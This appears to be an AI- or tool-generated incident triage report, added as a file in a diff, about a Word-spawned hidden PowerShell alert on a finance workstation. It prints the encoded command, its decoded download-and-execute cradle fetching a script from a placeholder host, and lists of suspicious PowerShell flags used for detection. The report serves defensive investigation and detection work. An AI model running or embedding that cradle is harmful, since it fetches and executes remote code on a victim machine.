@@ -1,0 +1,72 @@
+1. **Investigation Summary**  
+A high-severity alert was triggered by suspicious encoded PowerShell execution on a Finance department workstation. The process, initiated by `WINWORD.EXE`, decoded a command attempting to download a remote script from `http://192.0.2.10:8080/update.ps1`. The network connection and PowerShell command line flags (`-EncodedCommand`, `-WindowStyle Hidden`, `-NoProfile`, `-NOP`) align with known malicious behavior patterns. The risk score indicates a critical threat level, warranting immediate investigation.  
+
+---
+
+2. **Observed Facts**  
+- **Username**: `jdoe` (Finance department)  
+- **Hostname**: `FIN-LT-204`  
+- **Internal IP**: `10.20.15.34`  
+- **Parent Process**: `WINWORD.EXE`  
+- **Process**: `powershell.exe`  
+- **Command Line**: `powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAwAC4AMgAuADEAMAA6ADgAMAA4ADAALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA=`  
+- **Decoded Command**: `IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.10:8080/update.ps1')`  
+- **Destination IP**: `192.0.2.10`  
+- **Destination Port**: `8080`  
+- **URL**: `http://192.0.2.10:8080/update.ps1`  
+- **Risk Score**: `95`  
+- **Risk Level**: `Critical`  
+- **Suspicious Indicators**: `['-encodedcommand', '-enc', '-windowstyle hidden', '-noprofile', '-nop']`  
+- **Risk Reasons**:  
+  - Office application `WINWORD.EXE` spawned PowerShell.  
+  - Suspicious PowerShell options detected.  
+  - Decoded command attempts to download remote content.  
+  - Decoded command contains a remote URL.  
+  - Process generated an outbound network connection.  
+  - Device risk is currently Medium.  
+
+---
+
+3. **Likely Attack Hypothesis**  
+The decoded command suggests an attempt to download a remote PowerShell script (`update.ps1`) from a non-routable IP (`192.0.2.10`), which is commonly used in test environments but may also indicate a malicious server. The use of encoded commands and hidden window styles is typical of evasion techniques to avoid detection. The parent process (`WINWORD.EXE`) may indicate a phishing attack where the user was tricked into executing the script, possibly via a malicious document. The outbound connection to an untrusted IP and the absence of standard logging could signal a compromise.  
+
+---
+
+4. **Alternative Benign Explanation**  
+The command could represent a misconfigured or outdated automation script, such as a scheduled task or a legitimate update process using PowerShell with encoded commands. The use of `-WindowStyle Hidden` might be part of a legitimate background process, and the remote URL could reference an internal repository or a trusted server. However, the combination of encoded commands, hidden execution, and outbound traffic to a non-routable IP raises significant red flags for malicious activity.  
+
+---
+
+5. **Confidence Level**  
+High confidence (85–90%) that this represents a malicious PowerShell download attempt. The presence of encoded commands, hidden execution, and outbound network traffic to an untrusted IP strongly aligns with known indicators of compromise. However, without additional evidence (e.g., script content, file hashes, or IOC from the remote server), compromise cannot be definitively confirmed.  
+
+---
+
+6. **Missing Evidence**  
+- Content of the downloaded script (`update.ps1`) is not available.  
+- No file hashes or IOC from the remote server (`192.0.2.10`).  
+- No logs of the script’s execution or subsequent activity.  
+- No evidence of lateral movement or persistence mechanisms.  
+
+---
+
+7. **Recommended Investigation Actions**  
+- Verify the legitimacy of the remote server (`192.0.2.10`) and the script (`update.ps1`).  
+- Inspect the script’s content for malicious payloads (e.g., credential theft, persistence, or exfiltration).  
+- Check for additional PowerShell processes or network connections from `FIN-LT-204`.  
+- Review user activity logs for phishing attempts or suspicious document execution.  
+- Correlate with other alerts involving `jdoe` or the Finance department.  
+
+---
+
+8. **Recommended Containment Actions**  
+- Isolate `FIN-LT-204` from the network to prevent further outbound connections.  
+- Block traffic to `192.0.2.10:8080` at the firewall or endpoint level.  
+- Monitor for similar PowerShell activity or outbound connections from other hosts.  
+- Consider revoking `jdoe`’s access to sensitive systems if phishing is suspected.  
+- Collect and preserve logs for further analysis.  
+
+---
+
+9. **Detection Improvement Idea**  
+Implement rules to detect PowerShell processes initiated by office applications (e.g., `WINWORD.EXE`, `EXCEL.EXE`) with suspicious flags (`-EncodedCommand`, `-WindowStyle Hidden`, `-NoProfile`, `-NOP`). Additionally, monitor for outbound connections to non-routable IPs or unusual ports (e.g., `8080`) from finance or other high-risk departments.
